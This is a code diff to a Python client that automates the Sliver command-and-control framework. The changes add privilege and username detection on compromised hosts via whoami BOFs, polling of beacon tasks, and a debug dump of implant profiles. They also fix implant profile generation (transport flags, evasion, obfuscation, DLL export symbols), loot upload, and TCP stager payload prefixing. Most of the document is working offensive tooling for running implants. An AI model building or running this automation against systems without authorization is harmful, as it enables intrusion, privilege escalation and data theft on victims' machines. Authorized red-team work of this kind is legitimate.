@@ -70,14 +70,19 @@ _session_username_cache: dict[str, str] = {}
 
 
 def _persist_session_info(table: str, sid: str, hostname: str, username: str):
-    """Upsert hostname and username into the sessions/beacons DB table."""
+    """Upsert hostname and username into the sessions/beacons DB table.
+
+    Treats '<err>' the same as empty — if the Sliver proto reports '<err>'
+    for a field, we keep the existing DB value (which may have been resolved
+    from whoami/sa-whoami output during enrichment).
+    """
     try:
         from .database import execute_write
         execute_write(
             f"INSERT INTO {table} (id, hostname, username) VALUES (?, ?, ?) "
             f"ON CONFLICT(id) DO UPDATE SET "
             f"hostname = COALESCE(NULLIF(excluded.hostname, ''), {table}.hostname), "
-            f"username = COALESCE(NULLIF(excluded.username, ''), {table}.username)",
+            f"username = COALESCE(NULLIF(NULLIF(excluded.username, ''), '<err>'), {table}.username)",
             (sid, hostname, username),
         )
     except Exception:
@@ -326,6 +331,44 @@ async def list_all_pivot_listeners() -> list:
     return all_pivots
 
 
+def parse_username_from_whoami(output: str) -> str:
+    """Extract username from whoami or sa-whoami output.
+
+    sa-whoami BOF output typically starts with a line like:
+        UserName                SID
+        ====================== ==================
+        IIS APPPOOL\\DefaultAppPool S-1-5-82-...
+
+    whoami /all output has a "USER INFORMATION" section:
+        User Name                    SID
+        ============================ ==================
+        iis apppool\\defaultapppool   S-1-5-82-...
+
+    Returns the username (e.g. 'IIS APPPOOL\\DefaultAppPool') or empty string.
+    """
+    import re
+
+    if not output:
+        return ""
+
+    # Look for lines matching 'DOMAIN\\user  SID' pattern
+    # The username is before the SID (S-1-...)
+    for line in output.splitlines():
+        line = line.strip()
+        # Skip header/separator lines
+        if not line or line.startswith("=") or line.startswith("-"):
+            continue
+        if "UserName" in line and "SID" in line:
+            continue
+        # Match: some_text  S-1-...
+        m = re.match(r'^(.+?)\s+S-1-', line)
+        if m:
+            username = m.group(1).strip()
+            if username and "\\" in username:
+                return username
+    return ""
+
+
 def parse_privilege_level(whoami_output: str) -> str:
     """Parse whoami /all output and return the highest privilege level.
 
@@ -384,11 +427,14 @@ def parse_privilege_level(whoami_output: str) -> str:
     return detected
 
 
-async def detect_privilege_level(target_id: str, target_type: str = "session") -> str:
+async def detect_privilege_level(target_id: str, target_type: str = "session") -> tuple[str, str]:
     """Detect privilege level via sa-whoami BOF or whoami.exe fallback.
 
     Returns one of: 'enterprise_admin', 'domain_admin', 'backup_operator',
     'local_admin', or 'user'.
+
+    Also returns the raw whoami/sa-whoami output as a second value so callers
+    can extract the username from it.
     """
     if not _connected or _client is None:
         raise ConnectionError("Not connected to Sliver server")
@@ -404,12 +450,35 @@ async def detect_privilege_level(target_id: str, target_type: str = "session") -
 
         bof_path = get_bof_path("sa-whoami", interact.arch)
         if bof_path:
+            logger.info(f"Running sa-whoami BOF for {target_type} {target_id[:8]}")
             result = await call_bof(interact, bof_path.read_bytes(), entrypoint="go")
-            output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
-            if output.strip():
-                return parse_privilege_level(output)
-    except Exception:
-        pass  # Fall through to whoami.exe
+            logger.info(f"sa-whoami BOF returned type={type(result).__name__} for {target_type} {target_id[:8]}, "
+                       f"has_Response={hasattr(result, 'Response') and bool(result.Response)}, "
+                       f"has_Output={hasattr(result, 'Output') and bool(result.Output)}")
+
+            # For beacons, call_extension is NOT wrapped with @beacon_taskresult,
+            # so the immediate response contains a task ID, not the actual output.
+            if target_type == "beacon" and hasattr(result, 'Response') and result.Response:
+                is_async = getattr(result.Response, 'Async', False)
+                task_id = getattr(result.Response, 'TaskID', '')
+                logger.info(f"sa-whoami beacon response: Async={is_async}, TaskID={task_id[:8] if task_id else 'none'}")
+                if is_async and task_id:
+                    from sliver.pb.sliverpb import sliver_pb2
+                    result = await _await_beacon_task(
+                        target_id, task_id, sliver_pb2.CallExtension, timeout=300
+                    )
+                    if result is None:
+                        logger.info(f"sa-whoami beacon task timed out/failed for {target_id[:8]}, falling through to whoami.exe")
+
+            if result is not None:
+                output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+                if output.strip():
+                    logger.info(f"sa-whoami output for {target_id[:8]}: {output[:200]}")
+                    return parse_privilege_level(output), output
+                else:
+                    logger.info(f"sa-whoami returned empty output for {target_id[:8]}")
+    except Exception as e:
+        logger.info(f"sa-whoami BOF failed for {target_type} {target_id[:8]}: {e}")
 
     # Fallback: whoami.exe /all
     result = await interact.execute("whoami.exe", ["/all"], output=True)
@@ -418,7 +487,48 @@ async def detect_privilege_level(target_id: str, target_type: str = "session") -
         result = await asyncio.wait_for(result, timeout=300)
 
     stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
-    return parse_privilege_level(stdout)
+    return parse_privilege_level(stdout), stdout
+
+
+async def _await_beacon_task(beacon_id: str, task_id: str, response_type,
+                            timeout: float = 300, poll_interval: float = 5):
+    """Poll for a beacon task result and return the parsed protobuf response.
+
+    Beacon tasks are asynchronous — the server queues them and the beacon picks
+    them up on its next check-in.  This helper polls GetBeaconTaskContent until
+    the task state is 'completed', then parses the Response bytes.
+
+    Args:
+        beacon_id: The beacon ID.
+        task_id: The task ID returned in the initial RPC response.
+        response_type: The protobuf message class to parse the result into.
+        timeout: Maximum seconds to wait for the task to complete.
+        poll_interval: Seconds between poll attempts.
+
+    Returns:
+        Parsed protobuf response, or None if the task didn't complete in time.
+    """
+    from sliver.pb.clientpb import client_pb2
+    import time
+
+    deadline = time.monotonic() + timeout
+    while time.monotonic() < deadline:
+        try:
+            content = await _client._stub.GetBeaconTaskContent(
+                client_pb2.BeaconTask(ID=task_id), timeout=10
+            )
+            logger.debug(f"Beacon task {task_id[:8]} state={content.State!r}, has_response={bool(content.Response)}")
+            if content.State == "completed":
+                if content.Response and response_type is not None:
+                    result = response_type()
+                    result.ParseFromString(content.Response)
+                    return result
+                return None
+        except Exception as e:
+            logger.debug(f"Polling beacon task {task_id[:8]} failed: {e}")
+        await asyncio.sleep(poll_interval)
+    logger.warning(f"Beacon task {task_id[:8]} timed out after {timeout}s")
+    return None
 
 
 async def get_process_info(target_id: str, target_type: str = "session") -> tuple[str, str]:
@@ -441,6 +551,18 @@ async def get_process_info(target_id: str, target_type: str = "session") -> tupl
         req.Request.Timeout = 30 * 1_000_000_000  # 30s
 
         result = await _client._stub.GetPrivs(req, timeout=30)
+
+        # For beacons, the immediate response is empty — the actual data
+        # comes back when the beacon checks in and executes the task.
+        if target_type == "beacon" and result.Response and result.Response.Async:
+            task_id = result.Response.TaskID
+            if task_id:
+                logger.debug(f"GetPrivs queued as beacon task {task_id[:8]} for {target_id[:8]}")
+                result = await _await_beacon_task(
+                    target_id, task_id, sliver_pb2.GetPrivs, timeout=300
+                )
+                if result is None:
+                    return "", ""
 
         integrity = result.ProcessIntegrity if result.ProcessIntegrity else ""
         process_name = result.ProcessName if result.ProcessName else ""
@@ -716,6 +838,64 @@ async def get_profiles() -> list[dict]:
     return result
 
 
+async def dump_profile_debug(profile_name: str) -> dict:
+    """Fetch a profile from the server and return all raw config fields for debugging."""
+    profiles = await _fetch_profiles_raw()
+    profile = next((p for p in profiles if p.Name == profile_name), None)
+    if not profile:
+        return {"error": f"Profile '{profile_name}' not found"}
+    c = profile.Config
+    c2_urls = []
+    try:
+        c2_urls = [{"url": e.URL, "priority": e.Priority, "id": e.ID} for e in c.C2]
+    except Exception:
+        pass
+    exports = []
+    try:
+        exports = list(c.exports)
+    except Exception:
+        pass
+    return {
+        "name": profile.Name, "profile_id": profile.ID,
+        "config_id": c.ID, "implant_profile_id": c.ImplantProfileID,
+        "is_beacon": bool(c.IsBeacon),
+        "goos": c.GOOS, "goarch": c.GOARCH,
+        "template_name": c.TemplateName,
+        "debug": bool(c.Debug), "evasion": bool(c.Evasion),
+        "obfuscate_symbols": bool(c.ObfuscateSymbols),
+        "sgn_enabled": bool(c.SGNEnabled),
+        "format": int(c.Format),
+        "is_shellcode": bool(c.IsShellcode),
+        "is_shared_lib": bool(c.IsSharedLib),
+        "is_service": bool(c.IsService),
+        "run_at_load": bool(c.RunAtLoad),
+        "include_mtls": bool(c.IncludeMTLS),
+        "include_http": bool(c.IncludeHTTP),
+        "include_dns": bool(c.IncludeDNS),
+        "include_wg": bool(c.IncludeWG),
+        "include_namepipe": bool(c.IncludeNamePipe),
+        "include_tcp": bool(c.IncludeTCP),
+        "connection_strategy": c.ConnectionStrategy,
+        "c2": c2_urls,
+        "exports": exports,
+        "httpc2_config_name": c.HTTPC2ConfigName,
+        "net_go_enabled": bool(c.NetGoEnabled),
+        "traffic_encoders_enabled": bool(c.TrafficEncodersEnabled),
+        "max_connection_errors": int(c.MaxConnectionErrors),
+        "reconnect_interval": int(c.ReconnectInterval),
+        "beacon_interval": int(c.BeaconInterval),
+        "beacon_jitter": int(c.BeaconJitter),
+        "poll_timeout": int(c.PollTimeout),
+        "limit_hostname": c.LimitHostname,
+        "limit_username": c.LimitUsername,
+        "limit_datetime": c.LimitDatetime,
+        "limit_domain_joined": bool(c.LimitDomainJoined),
+        "limit_file_exists": c.LimitFileExists,
+        "limit_locale": c.LimitLocale,
+        "debug_file": c.DebugFile,
+    }
+
+
 def parse_profile_command(command: str) -> dict:
     """Parse a 'profiles new' style command string into a config dict.
 
@@ -756,7 +936,7 @@ def parse_profile_command(command: str) -> dict:
         "canaries": [],
         "strategy": "",
         "poll_timeout": 360,
-        "connection_strategy": "s",
+        "connection_strategy": "",
         "timeout": 60,
     }
 
@@ -781,8 +961,10 @@ def parse_profile_command(command: str) -> dict:
             i += 1
             if i < len(tokens):
                 addr = tokens[i]
-                # Build URL: proto://addr (add default port if missing)
                 if "://" not in addr:
+                    # Normalize: --http with port 443 → https (matches Sliver CLI behavior)
+                    if proto == "http" and addr.endswith(":443"):
+                        proto = "https"
                     addr = f"{proto}://{addr}"
                 config["c2_urls"].append(addr)
         elif tok in ("--named-pipe", "--tcp-pivot"):
@@ -916,6 +1098,7 @@ async def save_profile_raw(name: str, config_dict: dict) -> bool:
         config.IsBeacon = config_dict.get("is_beacon", True)
         config.GOOS = config_dict.get("os", "windows")
         config.GOARCH = config_dict.get("arch", "amd64")
+        config.TemplateName = "sliver"
         config.Debug = config_dict.get("debug", False)
         config.Evasion = config_dict.get("evasion", False)
         config.ObfuscateSymbols = not config_dict.get("skip_symbols", False)
@@ -923,6 +1106,7 @@ async def save_profile_raw(name: str, config_dict: dict) -> bool:
         config.ReconnectInterval = int(config_dict.get("reconnect_interval", 60)) * 1_000_000_000
         config.BeaconInterval = int(config_dict.get("beacon_interval", 60)) * 1_000_000_000
         config.BeaconJitter = int(config_dict.get("beacon_jitter", 30)) * 1_000_000_000
+        config.PollTimeout = int(config_dict.get("poll_timeout", 360)) * 1_000_000_000
         config.RunAtLoad = config_dict.get("run_at_load", False)
 
         fmt_val = config_dict.get("format", 2)
@@ -941,16 +1125,47 @@ async def save_profile_raw(name: str, config_dict: dict) -> bool:
         config.LimitFileExists = config_dict.get("limit_file_exists", "")
         config.LimitLocale = config_dict.get("limit_locale", "")
 
-        if config_dict.get("connection_strategy"):
-            config.ConnectionStrategy = config_dict["connection_strategy"]
+        # ConnectionStrategy: server expects "" (sequential), "r" (random), "rd" (random domain)
+        strategy = config_dict.get("connection_strategy", "")
+        if strategy:
+            # Normalize: user may type "s" for sequential (= empty), "r" for random, "rd" for random domain
+            strategy_map = {"s": "", "sequential": "", "r": "r", "random": "r", "rd": "rd"}
+            config.ConnectionStrategy = strategy_map.get(strategy.lower(), strategy)
 
-        # C2 URLs
+        # C2 URLs — also set Include* transport flags based on URL scheme
         for i, url in enumerate(config_dict.get("c2_urls", [])):
             url = url.strip()
             if url:
                 entry = config.C2.add()
                 entry.Priority = i
                 entry.URL = url
+                # Set transport include flags (server requires these for implant generation)
+                scheme = url.split("://")[0].lower() if "://" in url else ""
+                if scheme == "mtls":
+                    config.IncludeMTLS = True
+                elif scheme in ("http", "https"):
+                    config.IncludeHTTP = True
+                elif scheme == "dns":
+                    config.IncludeDNS = True
+                elif scheme == "wg":
+                    config.IncludeWG = True
+                elif scheme == "namedpipe":
+                    config.IncludeNamePipe = True
+                elif scheme == "tcppivot":
+                    config.IncludeTCP = True
+
+        # HTTP C2 config name — server always looks this up during generation
+        config.HTTPC2ConfigName = "default"
+
+        # Default export symbols — required for shellcode/shared-lib generation.
+        # The server stores exports as a comma-joined string; an empty repeated
+        # field round-trips as [""] which bypasses the server's len==0 default.
+        # These match the Sliver CLI defaults for Windows DLL/shellcode builds.
+        config.exports.append("StartW")
+        config.exports.append("VoidFunc")
+        config.exports.append("DllInstall")
+        config.exports.append("DllRegisterServer")
+        config.exports.append("DllUnregisterServer")
 
         # Canary domains
         for domain in config_dict.get("canaries", []):
@@ -960,6 +1175,27 @@ async def save_profile_raw(name: str, config_dict: dict) -> bool:
         profile = ImplantProfile()
         profile.Name = name
         profile.Config.CopyFrom(config)
+
+        # Log all config fields for debugging profile generation issues
+        logger.info(
+            "Profile '%s' config: GOOS=%s GOARCH=%s IsBeacon=%s Format=%s "
+            "IsShellcode=%s IsSharedLib=%s IsService=%s TemplateName=%s "
+            "ObfuscateSymbols=%s Debug=%s Evasion=%s RunAtLoad=%s "
+            "HTTPC2ConfigName=%s ConnectionStrategy='%s' "
+            "IncludeMTLS=%s IncludeHTTP=%s IncludeDNS=%s IncludeWG=%s "
+            "C2=[%s] MaxConnectionErrors=%s ReconnectInterval=%s "
+            "BeaconInterval=%s BeaconJitter=%s PollTimeout=%s",
+            name, config.GOOS, config.GOARCH, config.IsBeacon, config.Format,
+            config.IsShellcode, config.IsSharedLib, config.IsService,
+            config.TemplateName, config.ObfuscateSymbols, config.Debug,
+            config.Evasion, config.RunAtLoad,
+            config.HTTPC2ConfigName, config.ConnectionStrategy,
+            config.IncludeMTLS, config.IncludeHTTP, config.IncludeDNS,
+            config.IncludeWG,
+            ", ".join(e.URL for e in config.C2),
+            config.MaxConnectionErrors, config.ReconnectInterval,
+            config.BeaconInterval, config.BeaconJitter, config.PollTimeout,
+        )
 
         # Raw gRPC call with server-compatible serializer
         raw_call = _client._channel.unary_unary(
@@ -1219,14 +1455,16 @@ async def server_loot_content(loot_id: str) -> Optional[dict]:
         return None
 
 
-async def server_loot_add(name: str, data: bytes, is_text: bool = True) -> bool:
+async def server_loot_add(name: str, data: bytes, is_text: bool = True) -> Optional[str]:
     """Add a loot item to the Sliver server.
 
     Uses raw gRPC + server-compatible proto to work around field number
     mismatches in sliver-py 0.0.19.
+
+    Returns the server-assigned loot ID on success, or None on failure.
     """
     if not _connected or _client is None:
-        return False
+        return None
     try:
         from .sliver_proto import Loot as CompatLoot, LootFile
 
@@ -1242,11 +1480,15 @@ async def server_loot_add(name: str, data: bytes, is_text: bool = True) -> bool:
             request_serializer=CompatLoot.SerializeToString,
             response_deserializer=lambda raw: raw,
         )
-        await raw_call(loot, timeout=10)
-        return True
+        raw_bytes = await raw_call(loot, timeout=10)
+        if raw_bytes:
+            result = CompatLoot()
+            result.ParseFromString(raw_bytes)
+            return result.ID or None
+        return None
     except Exception as e:
         logger.error(f"Failed to add loot to server: {e}")
-        return False
+        return None
 
 
 async def start_stage_listener(protocol: str, host: str, port: int, stage_data: bytes) -> Optional[dict]:
@@ -1255,6 +1497,9 @@ async def start_stage_listener(protocol: str, host: str, port: int, stage_data: 
         return None
     try:
         if protocol == "tcp":
+            # TCP stagers expect a 4-byte little-endian size prefix before the payload
+            import struct
+            stage_data = struct.pack("<I", len(stage_data)) + stage_data
             job = await _client.start_tcp_stager_listener(host=host, port=port, data=stage_data)
         elif protocol == "http":
             job = await _client.start_http_stager_listener(host=host, port=port, data=stage_data)
